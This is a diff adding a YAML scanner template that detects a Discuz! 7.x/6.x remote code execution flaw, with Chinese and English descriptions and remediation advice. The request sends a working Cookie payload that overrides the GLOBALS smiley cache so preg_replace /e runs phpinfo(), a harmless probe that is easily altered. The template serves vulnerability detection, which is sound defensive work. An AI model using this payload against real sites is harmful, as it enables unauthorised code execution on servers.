@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-exp-discuz-globals-cookie-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /viewthread.php?tid=1&extra=page%3D1
+    Headers: 'Cookie: GLOBALS[_DCACHE][smilies][searcharray]=/.*/eui; GLOBALS[_DCACHE][smilies][replacearray]=phpinfo()'
+    PostData: ''
+    AdditionalParams: ''
+    Remark: register_globals 变量覆盖使表情缓存回调变为 preg_replace /e 执行 phpinfo()
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      phpinfo()
+      PHP Version
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-95
+CvssScore: '9.8'
+Fingerprint: Discuz
+Lang: [php]
+Tags: [rce, variable-override]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Discuz! 7.x/6.x 全局变量覆盖远程代码执行（phpinfo 探测）
+    Description: |
+      Discuz! 7.x / 6.x 在 register_globals 相关处理未彻底防御的情况下，Cookie 中的
+      GLOBALS[...] 键可直接覆盖全局缓存数组 _DCACHE。表情替换缓存被覆盖为
+      /.*/eui 与待执行代码后，页面渲染时 preg_replace 的 /e 修饰符会把替换串当 PHP 代码
+      执行，造成未授权代码执行。
+      判定依据（回显特征）：探测仅通过 replacearray 执行无参 phpinfo()，命中时响应体中
+      出现 phpinfo() 输出特征（PHP Version / phpinfo()），这是常规页面不可能出现的
+      内容，误报率低；探测不写文件不执行系统命令，无害。
+      已知边界：仅影响 Discuz 7.x / 6.x 老版本；tid 参数指向的帖子不存在时部分页面仍会
+      触发（变量覆盖发生在全局初始化阶段），但极端模板下可能不回显。
+    Solution: |
+      升级 Discuz! 至 X 系列或 7.2 最新补丁版本；部署层面对 Cookie 中 GLOBALS[ 开头的
+      键直接丢弃，服务器关闭 register_globals。
+  en:
+    Name: Discuz! 7.x/6.x GLOBALS Variable Override RCE (phpinfo Probe)
+    Description: |
+      Discuz! 7.x / 6.x fails to fully defend against register_globals style overriding:
+      GLOBALS[...] cookie keys can overwrite the global smiley cache array _DCACHE. With
+      the search/replace pair set to /.*/eui and attacker code, preg_replace's /e modifier
+      executes the replacement string as PHP code during page rendering, leading to
+      unauthenticated code execution.
+      Detection (echo feature): the probe executes only parameterless phpinfo() via
+      replacearray; a hit means the body contains phpinfo output (PHP Version / phpinfo()),
+      which normal pages never emit, so false positives are low. No file write, no system
+      command — harmless.
+      Known limits: affects old Discuz 7.x / 6.x only; if the referenced thread does not
+      exist some templates may not echo, though the override happens during global init.
+    Solution: |
+      Upgrade to the latest Discuz! 7.2 patch or the X series; drop cookie keys starting
+      with GLOBALS[ at the edge, and disable register_globals.
